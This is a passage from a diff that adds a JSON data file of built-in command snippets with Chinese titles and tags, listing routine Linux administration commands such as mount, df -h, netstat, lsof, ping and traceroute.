+      "note": "",
+      "tags": [
+        "文件",
+        "备份"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-c08400d938d7",
+      "category": "其他命令",
+      "title": "挂载磁盘到指定目录",
+      "command": "mount /dev/sdb1 /mnt/data",
+      "note": "",
+      "tags": [
+        "文件",
+        "挂载"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-812f188ccef7",
+      "category": "其他命令",
+      "title": "显示当前主机名",
+      "command": "hostname",
+      "note": "",
+      "tags": [
+        "系统",
+        "网络"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-0427412bbdd2",
+      "category": "其他命令",
+      "title": "显示当前用户的 ID 信息",
+      "command": "id",
+      "note": "",
+      "tags": [
+        "系统",
+        "用户"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-c0483864ea9d",
+      "category": "其他命令",
+      "title": "显示当前登录用户",
+      "command": "echo $USER",
+      "note": "",
+      "tags": [
+        "系统",
+        "用户"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-3e80c7a6bfc2",
+      "category": "其他命令",
+      "title": "显示当前系统日期和时间",
+      "command": "date",
+      "note": "",
+      "tags": [
+        "系统",
+        "时间"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b7dd06428858",
+      "category": "其他命令",
+      "title": "显示系统的负载信息",
+      "command": "uptime",
+      "note": "",
+      "tags": [
+        "系统",
+        "监控"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5676ae4966e6",
+      "category": "其他命令",
+      "title": "更改文件所有者和组",
+      "command": "chown user:group test.txt",
+      "note": "",
+      "tags": [
+        "文件",
+        "权限"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-5cfd0bfd2c45",
+      "category": "其他命令",
+      "title": "查找所有 .log 文件",
+      "command": "find / -name '*.log'",
+      "note": "",
+      "tags": [
+        "文件",
+        "查找"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-6791e7702b6c",
+      "category": "其他命令",
+      "title": "查看 80 端口的连接状态",
+      "command": "netstat -anp | grep :80",
+      "note": "",
+      "tags": [
+        "网络",
+        "状态查看"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-afe5c18345c0",
+      "category": "其他命令",
+      "title": "查看内存使用情况",
+      "command": "free -m",
+      "note": "",
+      "tags": [
+        "系统",
+        "内存"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b855f60e37da",
+      "category": "其他命令",
+      "title": "查看占用 80 端口的进程",
+      "command": "lsof -i :80",
+      "note": "",
+      "tags": [
+        "进程",
+        "端口"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-24828ab21ad0",
+      "category": "其他命令",
+      "title": "查看当前的路由表",
+      "command": "route -n",
+      "note": "",
+      "tags": [
+        "网络",
+        "路由"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-a4ad637a280c",
+      "category": "其他命令",
+      "title": "查看当前的防火墙规则",
+      "command": "iptables -L",
+      "note": "",
+      "tags": [
+        "网络",
+        "防火墙"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-b4945795baff",
+      "category": "其他命令",
+      "title": "查看正在运行的 Apache 进程",
+      "command": "ps aux | grep apache2",
+      "note": "",
+      "tags": [
+        "进程",
+        "查看"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-8f9c49d55d38",
+      "category": "其他命令",
+      "title": "查看磁盘空间使用情况",
+      "command": "df -h",
+      "note": "",
+      "tags": [
+        "磁盘",
+        "查看"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-aa53f1b10c23",
+      "category": "其他命令",
+      "title": "查看系统运行时间",
+      "command": "uptime",
+      "note": "",
+      "tags": [
+        "系统",
+        "诊断"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-1e8d7ab42f7e",
+      "category": "其他命令",
+      "title": "查询域名的 DNS 记录",
+      "command": "dig example.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "DNS"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-07a38647a99d",
+      "category": "其他命令",
+      "title": "测试与目标主机的连接",
+      "command": "ping -c 4 8.8.8.8",
+      "note": "",
+      "tags": [
+        "网络",
+        "测试"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-41f95bb6dfcc",
+      "category": "其他命令",
+      "title": "终止指定进程",
+      "command": "kill -9 1234",
+      "note": "",
+      "tags": [
+        "进程",
+        "管理"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    },
+    {
+      "id": "snip-f0a209071dc0",
+      "category": "其他命令",
+      "title": "追踪数据包到达目标的路由路径",
+      "command": "traceroute example.com",
+      "note": "",
+      "tags": [
+        "网络",
+        "诊断"
+      ],
+      "source": "builtin",
+      "favorite": false,
+      "usage_count": 0,
+      "last_used": "",
+      "created_at": "2026-12-03T11:43:37",
+      "updated_at": "2026-12-03T11:43:37"
+    }
+  ]
+}
